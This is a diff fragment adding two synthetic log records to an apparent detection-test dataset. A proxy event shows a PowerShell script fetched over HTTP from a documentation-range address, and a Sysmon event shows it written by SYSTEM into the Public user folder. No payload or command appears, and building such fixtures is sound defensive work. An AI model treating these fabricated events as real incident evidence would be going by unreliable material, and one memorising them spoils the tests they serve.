+     "record_ref": "v2draft05_change_window_public_download.jsonl#4",
+     "timestamp": "2026-03-22T10:21:09Z",
+     "source_ip": "10.30.4.44",
+     "dest_ip": "198.51.100.23",
+     "dest_port": 80,
+     "provider": "WebProxy",
+     "category": "proxy_http",
+     "metadata": {
+      "proxy_mode": "transparent",
+      "method": "GET",
+      "url": "http://198.51.100.23/inv.ps1",
+      "status": 200,
+      "bytes_received": 4812,
+      "content_type": "text/plain",
+      "user_agent": null
+     }
+    },
+    {
+     "event_uid": "v2draft05_change_window_public_download:5",
+     "dataset": "v2draft05_change_window_public_download",
+     "record_ref": "v2draft05_change_window_public_download.jsonl#5",
+     "timestamp": "2026-03-22T10:21:10Z",
+     "event_id": 11,
+     "hostname": "ws44",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 6602,
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "file_creation",
+     "metadata": {
+      "EventRecordID": 990413,
+      "ProcessGuid": "{3e7d2b90-88c1-65fd-7d02-000000003f00}",
+      "TargetFilename": "C:\\Users\\Public\\inv.ps1"
+     }
+    }
+   ],
+   "content_sha256": "505b7b8153dfb96a602506050ef802e25eded4ad5316eb518f9e0c2b1193d6d7"
+  }
+ ]
+}
